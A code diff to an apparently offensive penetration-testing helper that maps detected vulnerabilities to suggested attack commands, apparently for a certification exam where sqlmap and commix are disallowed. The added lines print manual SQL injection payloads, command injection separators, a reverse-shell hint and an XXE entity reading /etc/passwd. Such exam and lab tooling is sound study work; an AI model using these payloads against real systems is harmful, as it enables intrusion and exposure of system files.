@@ -58,15 +58,20 @@ def _attack_commands(scores: list[VectorScore], target: str, stack: dict) -> lis
 
         v = vs.vector
         if v == "LFI":
-            t = sig_url if sig_url != target else target
-            cmds.append(("LFI", f"lfireconv5 -t \"{t}\" --wizard"))
+            # Hand off to LFIRecon at the parameter, not at a URL with a payload
+            # already in it: LFIRecon builds its own payloads from "?param=".
+            base = (sig_url if sig_url != target else target).split("?")[0]
+            handoff = f"{base}?{param}=" if param else f"{base}?FUZZ"
+            cmds.append(("LFI", f"lfirecon -t \"{handoff}\" --wizard"))
         elif v == "SQLI":
-            p_flag = f" -p {param}" if param else ""
-            cmds.append(("SQLi", f"sqlmap -u \"{sig_url}\"{p_flag} --dbs --batch"))
+            # No sqlmap: automated SQL injection tooling is off-limits on the exam.
+            cmds.append(("SQLi", f"curl -gsk \"{sig_url}\" | grep -iE 'sql|syntax|mysql|odbc'\n"
+                                  f"  # confirm by hand, then:  ' ORDER BY 1-- -   to count columns\n"
+                                  f"  # then:  ' UNION SELECT 1,2,3-- -   and read from there"))
         elif v == "CMDI":
-            p_flag = f" -p {param}" if param else ""
-            cmds.append(("CMDI", f"commix -u \"{sig_url}\"{p_flag} --os-shell\n"
-                                  f"  # one-shot: commix -u \"{sig_url}\"{p_flag} --os-cmd=id"))
+            # No commix: it is the same class of automated exploitation tool as sqlmap.
+            cmds.append(("CMDI", f"curl -gsk \"{sig_url}\"   # separators to try by hand: ;id  |id  `id`  $(id)  %0aid\n"
+                                  f"  # then a reverse shell, with your own LHOST and LPORT"))
         elif v == "XXE":
             cmds.append(("XXE", f"# Send XML with <!ENTITY xxe SYSTEM 'file:///etc/passwd'> to {sig_url}"))
         elif v == "UPLOAD":
